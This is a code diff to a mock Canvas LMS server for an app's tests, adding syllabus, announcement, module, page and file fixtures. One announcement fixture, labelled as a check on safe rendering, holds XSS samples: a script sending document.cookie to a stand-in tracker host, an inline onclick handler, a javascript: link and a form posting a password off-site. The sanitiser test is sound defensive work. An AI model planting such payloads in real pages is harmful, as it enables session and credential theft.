@@ -20,6 +20,35 @@ function at(now: Date, dayOffset: number, hour: number, minute = 0): string {
 
 const SYLLABUS_TEXT = `<h2>Course Syllabus</h2><p>${'Grading is based on exams, quizzes, labs and participation. '.repeat(8)}</p>`
 
+/** A syllabus written out in Canvas's editor, with the things the app's HTML view has to handle. */
+const RICH_SYLLABUS = [
+  '<link rel="stylesheet" href="/mobile_theme.css"><script src="/mobile_theme.js"></script>',
+  '<h2>BIO 201: Cell Biology</h2>',
+  '<p><strong>Instructor:</strong> Prof. Elena Rivera &middot; <a href="mailto:rivera@school.example.edu">rivera@school.example.edu</a><br>',
+  '<strong>Office hours:</strong> Tuesdays and Thursdays, 2&ndash;4pm, Science Hall 214</p>',
+  '<h3>Grading</h3>',
+  '<table border="1"><thead><tr><th>Category</th><th>Weight</th><th>Notes</th></tr></thead><tbody>',
+  '<tr><td>Exams</td><td>45%</td><td>Two midterms and a cumulative final</td></tr>',
+  '<tr><td>Quizzes</td><td>20%</td><td>Your lowest quiz score is dropped</td></tr>',
+  '<tr><td>Labs</td><td>25%</td><td>Reports are due a week after each lab</td></tr>',
+  '<tr><td>Participation</td><td>10%</td><td>&nbsp;</td></tr></tbody></table>',
+  '<h3>Policies</h3>',
+  '<ul><li>Late labs lose 10% a day, up to 3 days.</li><li>Missed exams need a note from the Dean of Students.</li>',
+  '<li>Academic integrity: read the <a href="https://www.example.edu/integrity" target="_blank">university policy<span class="screenreader-only">Links to an external site.</span></a>.</li></ul>',
+  '<p>Growth rates in lab 6 use <img class="equation_image" src="/equation_images/N(t)%3DN_0e%5E%7Brt%7D" alt="LaTeX: N(t)=N_0e^{rt}" data-equation-content="N(t)=N_0e^{rt}">.</p>',
+  '<blockquote><p>Bring a lab notebook to every lab. No food or drink at the benches.</p></blockquote>'
+].join('')
+
+/** An announcement with a script, a tracking image and an off-site link, for checking it shows safely (#36). */
+const UNSAFE_MESSAGE = [
+  '<p onclick="steal()">Welcome to <strong>BIO 201</strong>! Start with the reading below.</p>',
+  "<script>fetch('https://tracker.example/steal?c=' + document.cookie)</script><style>p { color: red }</style>",
+  '<img src="https://tracker.example/pixel.gif?u=42" width="1" height="1" alt="">',
+  '<p>Read <a href="https://www.example.org/cell-biology-primer" target="_blank">this primer<span class="screenreader-only">Links to an external site.</span></a>',
+  ' and <a href="javascript:alert(document.cookie)">don&rsquo;t click this</a>.</p>',
+  '<form action="https://tracker.example/form"><input name="password" value="secret"><button>Send</button></form>'
+].join('')
+
 /** A course's assignment groups, grade settings and totals, from mock-grades.json. */
 function gradeData(id: number) {
   return mockGrades.courses.find((c) => c.id === id)
@@ -242,7 +271,7 @@ function fixtures(now: Date) {
       id: 101,
       name: 'BIO 201: Cell Biology',
       course_code: 'BIO 201',
-      syllabus_body: SYLLABUS_TEXT,
+      syllabus_body: RICH_SYLLABUS,
       term: fall,
       ...gradeFields(101)
     },
@@ -470,6 +499,29 @@ function fixtures(now: Date) {
       posted_at: at(now, -20, 10),
       user_name: 'Prof. Haddad',
       message: '<p>Too old to show.</p>'
+    },
+    // Older than the dashboard's two weeks, so they only show on the course's Announcements page.
+    {
+      id: 8005,
+      title: 'Lab 6 plan and the week ahead',
+      context_code: 'course_101',
+      posted_at: at(now, -16, 8, 45),
+      user_name: 'Prof. Rivera',
+      message: [
+        '<h3>This week</h3><ol><li>Read chapter 8 before Tuesday.</li><li>Lab 6 is on Thursday:<ul><li>Bring goggles</li><li>Print the worksheet</li></ul></li></ol>',
+        '<p>Here&rsquo;s the setup for the bench:</p><p><img src="/courses/101/files/701/preview?verifier=mock" alt="Lab 6 bench setup"></p>',
+        '<p>Watch this before lab:</p><iframe src="https://www.youtube.com/embed/mock123" title="Pipetting basics" width="560" height="315"></iframe>',
+        '<p>Use this to log your readings:</p><pre>time (min)  absorbance\n0           0.00\n5           0.12</pre>'
+      ].join(''),
+      attachments: [{ id: 702, display_name: 'Lab 6 worksheet.pdf', url: '/files/702/download?verifier=mock', size: 184320 }]
+    },
+    {
+      id: 8006,
+      title: 'Welcome to BIO 201',
+      context_code: 'course_101',
+      posted_at: at(now, -30, 9),
+      user_name: 'Prof. Rivera',
+      message: UNSAFE_MESSAGE
     }
   ]
 
@@ -532,6 +584,233 @@ function fixtures(now: Date) {
   }
 
   return { courses, planner, missing, announcements, tabs, teachers, colors }
+}
+
+// Modules, pages and files. Course 101 has modules (its Pages and Files sections are off, but
+// pages in its modules still open); 102 has pages and files.
+function courseContent(now: Date) {
+  const item = (
+    id: number,
+    position: number,
+    type: string,
+    title: string,
+    more: Record<string, unknown> = {}
+  ): Record<string, unknown> => ({
+    id,
+    position,
+    type,
+    title,
+    indent: 0,
+    ...(type !== 'SubHeader' && { html_url: `/courses/101/modules/items/${id}` }),
+    ...more
+  })
+  const done = (type: string, completed = true) => ({ completion_requirement: { type, completed } })
+  const waitingOn = (moduleId: number, name: string) => ({
+    content_details: { locked_for_user: true, lock_info: { asset_string: 'x', context_module: { id: moduleId, name } } }
+  })
+  const modules: Record<number, Record<string, unknown>[]> = {
+    101: [
+      {
+        id: 501,
+        name: 'Week 1: Cells and membranes',
+        position: 1,
+        state: 'completed',
+        requirement_type: 'all',
+        require_sequential_progress: false,
+        prerequisite_module_ids: [],
+        items: [
+          item(1101, 1, 'SubHeader', 'Before class'),
+          item(1102, 2, 'Page', 'Lab safety', { page_url: 'lab-safety', ...done('must_view') }),
+          item(1103, 3, 'File', 'Week 1 slides.pdf', { content_id: 701, ...done('must_view') }),
+          item(1104, 4, 'ExternalUrl', 'Cell structure explorer', {
+            external_url: 'https://example.org/cells',
+            new_tab: true,
+            ...done('must_view')
+          }),
+          item(1105, 5, 'SubHeader', 'After class'),
+          item(1106, 6, 'Assignment', 'Lab 4: Microscopy', {
+            content_id: 6124,
+            ...done('must_submit'),
+            content_details: { points_possible: 30, locked_for_user: false }
+          })
+        ]
+      },
+      {
+        id: 502,
+        name: 'Week 2: Enzymes',
+        position: 2,
+        state: 'started',
+        requirement_type: 'all',
+        require_sequential_progress: true,
+        prerequisite_module_ids: [501],
+        items: [
+          item(1201, 1, 'Page', 'Enzyme kinetics notes', { page_url: 'enzyme-notes', ...done('must_view') }),
+          item(1202, 2, 'Assignment', 'Lab Report 8: Enzyme Kinetics', {
+            content_id: 9009,
+            ...done('must_submit', false),
+            content_details: { due_at: at(now, 5, 23, 59), points_possible: 40, locked_for_user: false }
+          }),
+          item(1203, 3, 'Discussion', 'Enzymes around you', {
+            content_id: 8101,
+            indent: 1,
+            ...done('must_contribute', false),
+            ...waitingOn(502, 'Week 2: Enzymes')
+          }),
+          item(1204, 4, 'Quiz', 'Quiz 8: Enzymes', {
+            content_id: 6118,
+            completion_requirement: { type: 'min_score', min_score: 16, completed: false },
+            ...waitingOn(502, 'Week 2: Enzymes')
+          })
+        ]
+      },
+      {
+        id: 503,
+        name: 'Week 3: Cell respiration',
+        position: 3,
+        state: 'locked',
+        unlock_at: at(now, 5, 8),
+        requirement_type: 'all',
+        prerequisite_module_ids: [502],
+        items: [
+          item(1301, 1, 'Page', 'Respiration reading', { page_url: 'respiration-reading', ...done('must_view', false) }),
+          item(1302, 2, 'File', 'Lab 9 handout.pdf', { content_id: 702 }),
+          item(1303, 3, 'ExternalTool', 'Lab simulation', { content_id: 4 })
+        ]
+      },
+      {
+        id: 504,
+        name: 'Final review',
+        position: 4,
+        state: 'locked',
+        requirement_type: 'one',
+        prerequisite_module_ids: [503],
+        items: [
+          item(1401, 1, 'Page', 'Final review guide', { page_url: 'final-review-guide', ...done('must_view', false) }),
+          item(1402, 2, 'Assignment', 'Lab safety training', { content_id: 6125, ...done('must_mark_done', false) })
+        ]
+      },
+      // Its items come from their own request, as for a module with more than 100.
+      { id: 505, name: 'Extra reading', position: 5, state: 'unlocked', requirement_type: 'all', items_count: 3 }
+    ]
+  }
+  const moduleItems: Record<number, Record<string, unknown>[]> = {
+    505: [
+      item(1501, 1, 'Page', 'Further reading', { page_url: 'further-reading' }),
+      item(1502, 2, 'File', 'Chapter 9 (posted later).pdf', {
+        content_id: 703,
+        indent: 1,
+        content_details: { locked_for_user: true, lock_info: { asset_string: 'attachment_703', unlock_at: at(now, 3, 9) } }
+      }),
+      item(1503, 3, 'File', 'Quiz 7 answer key.pdf', {
+        content_id: 704,
+        indent: 1,
+        content_details: {
+          locked_for_user: true,
+          lock_info: { asset_string: 'attachment_704', lock_at: at(now, -2, 23, 59), can_view: true }
+        }
+      })
+    ]
+  }
+
+  const page = (courseId: number, url: string, title: string, updatedDays: number, body: string | null, more = {}) => ({
+    url,
+    title,
+    page_id: url.length,
+    created_at: at(now, updatedDays - 30, 9),
+    updated_at: at(now, updatedDays, 9),
+    front_page: false,
+    published: true,
+    locked_for_user: false,
+    html_url: `/courses/${courseId}/pages/${url}`,
+    body,
+    ...more
+  })
+  const pages: Record<number, ReturnType<typeof page>[]> = {
+    101: [
+      page(101, 'lab-safety', 'Lab safety', -40,
+        '<h2>Before every lab</h2><ol><li>Tie back long hair.</li><li>Wear goggles and closed shoes.</li><li>Know where the eyewash station is.</li></ol><p>Questions? Ask a TA or read the <a href="https://example.org/lab-safety">safety handbook</a>.</p>'),
+      page(101, 'enzyme-notes', 'Enzyme kinetics notes', -9,
+        '<h2>Michaelis–Menten</h2><p>The rate is <img class="equation_image" alt="LaTeX: v = \\frac{V_{max}[S]}{K_m + [S]}" data-equation-content="v = \\frac{V_{max}[S]}{K_m + [S]}">.</p><table><tr><th>Term</th><th>Meaning</th></tr><tr><td>V<sub>max</sub></td><td>The fastest rate</td></tr><tr><td>K<sub>m</sub></td><td>The substrate level at half that rate</td></tr></table>'),
+      page(101, 'respiration-reading', 'Respiration reading', -1, null, {
+        locked_for_user: true,
+        lock_info: { asset_string: 'wiki_page_3', context_module: { id: 503, name: 'Week 3: Cell respiration' } }
+      }),
+      page(101, 'final-review-guide', 'Final review guide', -1, null, {
+        locked_for_user: true,
+        lock_info: { asset_string: 'wiki_page_4', context_module: { id: 504, name: 'Final review' } }
+      }),
+      page(101, 'further-reading', 'Further reading', -20,
+        '<p>For the curious:</p><ul><li><a href="https://example.org/mitochondria">Mitochondria, in depth</a></li><li><a href="/courses/101/files/705">Review article (PDF)</a></li></ul>')
+    ],
+    102: [
+      page(102, 'start-here', 'Start here', -50,
+        '<h2>Welcome to General Chemistry</h2><p>Start with the <a href="/courses/102/assignments/syllabus">syllabus</a>, then read <a href="/courses/102/pages/lab-safety-rules">Lab safety rules</a>.</p>',
+        { front_page: true }),
+      page(102, 'lab-safety-rules', 'Lab safety rules', -45, '<ul><li>Goggles on at all times.</li><li>No food or drink.</li></ul>'),
+      page(102, 'office-hours', 'Office hours', -3, '<p><strong>Dr. Okafor:</strong> Mondays 1–3pm, Chem 210.</p>'),
+      page(102, 'exam-1-study-guide', 'Exam 1 study guide', -1, null, {
+        locked_for_user: true,
+        lock_info: { asset_string: 'wiki_page_9', unlock_at: at(now, 2, 8) }
+      }),
+      page(102, 'week-2-notes', 'Week 2 notes', -30, '<p>Stoichiometry.</p>'),
+      page(102, 'week-10-notes', 'Week 10 notes', -2, '<p>Equilibrium.</p>')
+    ]
+  }
+
+  const folder = (id: number, name: string, parent: number | null, more = {}) => ({
+    id,
+    name,
+    full_name: name,
+    parent_folder_id: parent,
+    updated_at: at(now, -10, 9),
+    locked_for_user: false,
+    hidden_for_user: false,
+    ...more
+  })
+  const file = (id: number, folderId: number, name: string, size: number, mime: string, updatedDays: number, more = {}) => ({
+    id,
+    folder_id: folderId,
+    display_name: name,
+    filename: name.replaceAll(' ', '+'),
+    size,
+    mime_class: mime,
+    modified_at: at(now, updatedDays, 10),
+    updated_at: at(now, updatedDays, 10),
+    url: `/files/${id}/download?download_frd=1&verifier=mock`,
+    locked_for_user: false,
+    hidden_for_user: false,
+    ...more
+  })
+  const folders: Record<number, ReturnType<typeof folder>[]> = {
+    101: [folder(400, 'course files', null)],
+    102: [
+      folder(300, 'course files', null),
+      folder(301, 'Lectures', 300),
+      folder(302, 'Week 1', 301),
+      folder(303, 'Week 10', 301),
+      folder(304, 'Labs', 300),
+      folder(305, 'Answer keys', 300, { hidden: true, hidden_for_user: true }),
+      folder(306, 'Exams', 300, { locked_for_user: true, unlock_at: at(now, 6, 8) })
+    ],
+    103: [folder(500, 'course files', null)]
+  }
+  const files: Record<number, ReturnType<typeof file>[]> = {
+    102: [
+      file(555, 300, 'Syllabus.pdf', 182_000, 'pdf', -60),
+      file(556, 300, 'Periodic table.png', 640_000, 'image', -60),
+      file(557, 302, 'Lecture 1.pptx', 4_200_000, 'ppt', -50),
+      file(558, 303, 'Lecture 10.pptx', 5_600_000, 'ppt', -2),
+      file(559, 304, 'Lab 1 handout.pdf', 210_000, 'pdf', -40),
+      file(560, 304, 'Lab 1 data.csv', 3_200, 'text', -1, {
+        locked_for_user: true,
+        url: '',
+        lock_info: { asset_string: 'attachment_560', unlock_at: at(now, 1, 8) }
+      }),
+      file(561, 305, 'Exam 1 answers.pdf', 90_000, 'pdf', -5)
+    ]
+  }
+
+  return { modules, moduleItems, pages, folders, files }
 }
 
 function send(res: ServerResponse, status: number, body: unknown, headers: Record<string, string> = {}) {
@@ -676,6 +955,35 @@ export function startMockCanvas(
       return tabs ? paginate(req, res, origin, tabs, 4) : send(res, 404, { errors: [{ message: 'not found' }] })
     }
 
+    const content = courseContent(now)
+    const contentMatch = path.match(/^\/api\/v1\/courses\/(\d+)\/(modules|pages|folders|files)(?:\/([^/]+))?(\/items)?$/)
+    if (contentMatch) {
+      const [, id, kind, key, items] = contentMatch
+      const courseId = Number(id)
+      if (!data.courses.some((c) => c.id === courseId)) return send(res, 404, { errors: [{ message: 'not found' }] })
+      // Like Canvas: the list of pages is gone when Pages is off, and files are refused when Files
+      // is off; folders, modules and each page still answer.
+      const off = (tabId: string) =>
+        !(data.tabs[courseId] as { id: string; hidden?: boolean }[] | undefined)?.some((t) => t.id === tabId && !t.hidden)
+      if (kind === 'modules' && !key) return paginate(req, res, origin, content.modules[courseId] ?? [], 3)
+      if (kind === 'modules' && items) return paginate(req, res, origin, content.moduleItems[Number(key)] ?? [], 2)
+      if (kind === 'pages' && !key) {
+        if (off('pages')) return send(res, 404, { message: 'That page has been disabled for this course' })
+        return paginate(req, res, origin, (content.pages[courseId] ?? []).map(({ body: _body, ...page }) => page), 4)
+      }
+      if (kind === 'pages' && key) {
+        const page = (content.pages[courseId] ?? []).find((p) => p.url === decodeURIComponent(key))
+        if (!page) return send(res, 404, { errors: [{ message: 'page not found' }] })
+        const { body, ...rest } = page
+        return send(res, 200, page.locked_for_user ? rest : { ...rest, body })
+      }
+      if (kind === 'folders' && !key) return paginate(req, res, origin, content.folders[courseId] ?? [], 4)
+      if (kind === 'files' && !key) {
+        if (off('files')) return send(res, 403, { status: 'unauthorized', errors: [{ message: 'user not authorized to perform that action' }] })
+        return paginate(req, res, origin, content.files[courseId] ?? [], 4)
+      }
+    }
+
     const usersMatch = path.match(/^\/api\/v1\/courses\/(\d+)\/users$/)
     if (usersMatch) {
       const teachers = data.teachers[Number(usersMatch[1])]
@@ -710,7 +1018,11 @@ export function startMockCanvas(
           const sameCourse = all.filter((other) => other.context_code === a.context_code)
           return sameCourse.every((other) => other.posted_at <= a.posted_at)
         })
-        .map((a) => ({ ...a, html_url: `${origin}/courses/${a.context_code.slice(7)}/discussion_topics/${a.id}` }))
+        .map((a) => ({
+          ...a,
+          html_url: `${origin}/courses/${a.context_code.slice(7)}/discussion_topics/${a.id}`,
+          read_state: a.id === 8001 ? 'unread' : 'read'
+        }))
       return send(res, 200, items)
     }
 
